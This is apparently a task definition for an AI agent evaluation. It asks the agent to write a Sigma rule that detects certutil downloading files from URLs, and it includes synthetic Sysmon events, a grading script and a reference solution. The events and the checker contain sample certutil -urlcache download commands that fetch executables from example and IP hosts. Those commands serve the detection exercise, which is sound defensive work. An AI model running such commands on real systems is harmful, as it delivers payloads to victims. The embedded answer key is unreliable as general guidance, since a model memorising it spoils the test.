@@ -1,0 +1,95 @@
+harness = "bsoc"
+prompt = "Attackers on our network use certutil to download payloads. events/sysmon.jsonl has Sysmon process creation events (EventID 1), some malicious and some normal admin use of certutil. Write a Sigma rule in rules/certutil-download.yml that detects certutil being used to download a file from a URL. It must match every malicious download in the sample and none of the normal certutil use, and it should also catch variations of the same technique (other paths, upper/lower case, / instead of - for options). Test it before you finish."
+timeout_s = 1200
+max_steps = 40
+tags = ["defence", "sigma", "detection"]
+git = false
+
+[setup]
+script = '''
+mkdir -p events rules
+python3 - <<'PY'
+import json, random
+rng = random.Random(77)
+def ev(cmd, image="C:\\Windows\\System32\\certutil.exe", parent="C:\\Windows\\System32\\cmd.exe", user="CORP\\it.admin"):
+    return {"EventID": 1, "UtcTime": "2026-03-03 10:%02d:%02d.000" % (rng.randint(0, 59), rng.randint(0, 59)),
+            "Computer": rng.choice(["WS-ENG-02", "WS-HR-05", "SRV-FS-01"]), "Image": image, "CommandLine": cmd,
+            "ParentImage": parent, "User": user, "IntegrityLevel": "Medium"}
+mal = [ev("certutil.exe -urlcache -split -f http://45.77.10.3/p.exe C:\\Users\\Public\\p.exe", user="CORP\\p.huber"),
+       ev("certutil  -urlcache -f https://paste.example.org/raw/x1 %TEMP%\\x1.txt", parent="C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", user="CORP\\p.huber"),
+       ev("certutil.exe /urlcache /split /f http://update-check.example.net/u.dll u.dll", user="CORP\\s.keller")]
+ben = [ev("certutil -hashfile C:\\IT\\setup.msi SHA256"),
+       ev("certutil.exe -urlcache *"),
+       ev("certutil -urlcache * delete"),
+       ev("certutil -dump C:\\IT\\certs\\root.cer"),
+       ev("certutil -verify -urlfetch C:\\IT\\certs\\server.cer"),
+       ev("certutil -encode C:\\IT\\a.bin C:\\IT\\a.b64"),
+       ev("certutil -store my"),
+       ev("\"C:\\Program Files\\Git\\usr\\bin\\curl.exe\" -fsSLo C:\\IT\\tool.zip https://github.com/org/tool/releases/tool.zip", image="C:\\Program Files\\Git\\usr\\bin\\curl.exe")]
+other = [ev("C:\\Windows\\system32\\svchost.exe -k netsvcs", image="C:\\Windows\\System32\\svchost.exe", parent="C:\\Windows\\System32\\services.exe", user="NT AUTHORITY\\SYSTEM") for _ in range(30)]
+allev = mal + ben + other
+rng.shuffle(allev)
+with open("events/sysmon.jsonl", "w") as fh:
+    for e in allev:
+        fh.write(json.dumps(e) + "\n")
+PY
+'''
+
+[check]
+shell = '''
+test -s rules/certutil-download.yml
+PYTHONPATH=/app/src python3 - <<'PY'
+import json, sys
+from biss_harness.tools.soc import parse_sigma, _eval
+rule, trees, problems, _ = parse_sigma(open("rules/certutil-download.yml").read())
+if problems or not trees:
+    sys.exit(f"rule problems: {problems}")
+det = rule["detection"]
+def hit(e):
+    return any(_eval(t, e, det, json.dumps(e)) for t in trees)
+def e(cmd, image="C:\\Windows\\System32\\certutil.exe"):
+    return {"EventID": 1, "Image": image, "CommandLine": cmd, "ParentImage": "C:\\Windows\\explorer.exe", "User": "CORP\\x"}
+sample = [json.loads(l) for l in open("events/sysmon.jsonl")]
+mal = [s for s in sample if "certutil" in s["CommandLine"].lower() and "://" in s["CommandLine"] and "urlcache" in s["CommandLine"].lower()]
+assert len(mal) == 3
+pos = mal + [
+    e("CertUtil.exe -URLCache -Split -F http://198.51.100.9/a.bin a.bin", image="C:\\Windows\\SysWOW64\\CertUtil.exe"),
+    e("certutil /URLCACHE /f https://evil.example.com/b.ps1 C:\\Users\\Public\\b.ps1"),
+]
+neg = [s for s in sample if s not in mal] + [
+    e("certutil -urlcache *"),
+    e("certutil.exe -hashfile C:\\tmp\\x.iso MD5"),
+    e("certutil -viewstore -enterprise"),
+]
+miss = [p["CommandLine"] for p in pos if not hit(p)]
+fp = [n["CommandLine"] for n in neg if hit(n)]
+if miss or fp:
+    sys.exit(f"missed: {miss}\nfalse positives: {fp}")
+print("ok")
+PY
+'''
+
+[solution]
+script = '''
+mkdir -p rules
+cat > rules/certutil-download.yml <<'YML'
+title: Certutil download via urlcache
+id: 0b8f3a4e-5a3c-4c1e-9d7a-2f1d6c9b8e11
+status: experimental
+description: certutil -urlcache with a URL, used to download payloads
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  sel_img:
+    Image|endswith: '\certutil.exe'
+  sel_cache:
+    CommandLine|contains|windash: '-urlcache'
+  sel_url:
+    CommandLine|contains: '://'
+  condition: all of sel_*
+falsepositives:
+  - Rare admin downloads with certutil
+level: high
+YML
+'''
